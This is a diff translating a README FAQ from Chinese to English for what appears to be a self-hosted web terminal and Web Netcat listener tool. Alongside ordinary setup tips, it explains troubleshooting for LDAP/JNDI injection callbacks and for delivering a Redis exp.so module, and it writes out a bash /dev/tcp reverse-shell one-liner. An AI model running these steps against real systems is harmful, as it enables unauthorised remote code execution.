-**终端里选中文本按 `Cmd+C` 复制不出来**：先确认文本确实被选中（有高亮）。快捷键为 macOS `Cmd+C`、Windows / Linux `Ctrl+Shift+C`；`Ctrl+C` 仍用于发送 SIGINT，不会复制。canvas 渲染的选区不是 DOM 选区，所以由前端接管写入剪贴板。
+**Selecting text and pressing `Cmd+C` copies nothing**: first make sure the text really is selected (highlighted). The shortcuts are `Cmd+C` on macOS and `Ctrl+Shift+C` on Windows / Linux; `Ctrl+C` still sends SIGINT and never copies. Canvas-rendered selection is not a DOM selection, so the frontend handles the clipboard write.
 
-**能不能在远端复制文件后，到本地 Finder / 资源管理器里直接粘贴？**：不能。浏览器 Clipboard API 只允许写入文本和图片，无法把任意文件或文件夹放进系统剪贴板。请用文件面板的「拖出下载」或「同步到本地」。
+**Can I copy a file on the remote side and paste it straight into my local Finder / Explorer?** No. The browser Clipboard API only allows writing text and images, not arbitrary files or folders. Use "drag out to download" or "sync to local" in the file panel.
 
-**列表里没有我的密钥**：确认 `~/.ssh` 已只读挂载进容器，或在「密钥管理」里点「扫描 ~/.ssh」；加密私钥也能导入，但连接时需填口令。
+**My key is not in the list**: make sure `~/.ssh` is mounted read-only into the container, or click "scan ~/.ssh" in "key management"; encrypted private keys can be imported but need the passphrase when connecting.
 
-**卡片背景一直是图标**：说明还没有成功截图，先完整连一次会话（会话中会每 10 秒更新，关闭时会立即更新）。
+**The card background stays an icon**: no successful screenshot yet — run one full session (it updates every 10 seconds during a session and immediately on close).
 
-**端口冲突**：改 `docker-compose.yml` 中 `"8088:8080"` 的宿主机侧端口后 `docker compose up -d`。
+**Port conflict**: change the host-side port in `"8088:8080"` in `docker-compose.yml`, then `docker compose up -d`.
 
-**Web Netcat 监听显示「运行中」但外部连不进来**：Docker 部署时端口必须在 `docker-compose.yml` 的 `ports:` 里映射过（默认只有 `8888 / 6379 / 1389 / 8090 / 1099` 和 `9000-9010`），新监听换了别的端口要补一行映射；容器内 `bind` 应为 `0.0.0.0`（填 `127.0.0.1` 只有容器自己能连）。
+**A Web Netcat listener shows "running" but nothing can connect**: in the Docker deployment the port must be mapped in `ports:` of `docker-compose.yml` (by default only `8888 / 6379 / 1389 / 8090 / 1099` and `9000-9010`), so add a mapping line for any new port; the container-side `bind` should be `0.0.0.0` (with `127.0.0.1` only the container itself can connect).
 
-**规则不触发 / 只触发一次**：确认规则勾了启用、`pattern` 与实际字节一致（Redis 客户端可能发大写、或带 `\r\n`，用 `hex` 或 `ignore_case` 更稳）；命中后匹配窗口会清空，同一段数据不会重复触发，`send_times` 设成 `0` 才是不限次数。
+**Rules do not fire / fire only once**: make sure the rule is enabled and that `pattern` matches the actual bytes (Redis clients may send uppercase or add `\r\n`; `hex` or `ignore_case` is more reliable); the match window is cleared after a hit so the same bytes never fire twice — only `send_times` set to `0` is unlimited.
 
-**LDAP / JNDI 注入后目标没回连**：`javaCodeBase` 里的主机不能是 `127.0.0.1`（那是目标机自己），要在 `.env` 里把 `NETCAT_PUBLIC_HOST` 设成目标机能访问到的服务端 IP，`docker compose up -d` 重建生效；同时确认对应的 `http` 监听已启动且 payload 文件确实在 `data/netcat-payloads/`。
+**The target does not call back after an LDAP / JNDI injection**: the host in `javaCodeBase` must not be `127.0.0.1` (that is the target itself). Set `NETCAT_PUBLIC_HOST` in `.env` to a server IP the target can reach and rebuild with `docker compose up -d`; also make sure the matching `http` listener is started and the payload file really exists in `data/netcat-payloads/`.
 
-**Redis 模块加载失败**：`exp.so` 是 x86-64 Linux ELF，目标架构不符会报 `Module load failed`；投递时规则要选 `wrap: bulk`，否则模块内容不会被当成 RDB/模块数据写入。
+**Redis module load fails**: `exp.so` is an x86-64 Linux ELF and a mismatched target architecture reports `Module load failed`; when delivering, the rule must use `wrap: bulk`, otherwise the module bytes are not written as RDB/module data.
 
-**反弹 shell 里终端没反应**：先用 `bash -c 'bash -i >& /dev/tcp/<IP>/<端口> 0>&1'` 验证通路，再检查是否被 `max_conns` 或自动命令集的 `wait_for` 超时卡住（`wait_for` 默认最多等 10 s，超时后也会发送）。
+**Nothing responds in the reverse shell**: first verify the path with `bash -c 'bash -i >& /dev/tcp/<ip>/<port> 0>&1'`, then check whether `max_conns` or the auto command set's `wait_for` timeout is blocking it (`wait_for` waits at most 10 s by default and sends anyway after the timeout).
 
-## 说明
+## Notes
 
-本项目面向内网 / 自用场景，默认没有账号体系与 TLS。若要暴露到公网，请自行在反向代理层加认证与 HTTPS。
+This project targets internal / personal use and ships without an account system or TLS. If you expose it to the public internet, add authentication and HTTPS at the reverse proxy layer.
 
 ## License
 
